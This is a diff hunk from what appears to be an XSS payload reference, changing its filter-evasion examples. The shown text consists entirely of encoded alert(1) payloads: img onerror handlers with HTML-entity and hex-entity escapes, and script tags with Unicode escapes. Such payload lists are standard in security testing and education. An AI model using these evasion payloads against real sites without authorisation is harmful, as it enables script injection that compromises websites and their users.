@@ -24,18 +24,16 @@
 
 ```html
 <!-- HTML entity encoding -->
-<img src="x" onerror="&#97;&#108;&#101;&#114;&#116;(1)" />
+<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>
 
 <!-- Hex encoding -->
-<img src="x" onerror="&#x61;&#x6c;&#x65;&#x72;&#x74;(1)" />
+<img src=x onerror=&#x61;&#x6c;&#x65;&#x72;&#x74;(1)>
 
 <!-- Unicode encoding -->
-<script>
-  alert(1);
-</script>
+<script>\u0061lert(1)</script>
 
 <!-- Mixed encoding -->
-<img src="x" onerror="\u0061\u006cert(1)" />
+<img src=x onerror=\u0061\u006cert(1)>
 ```
 
 #### JavaScript Obfuscation
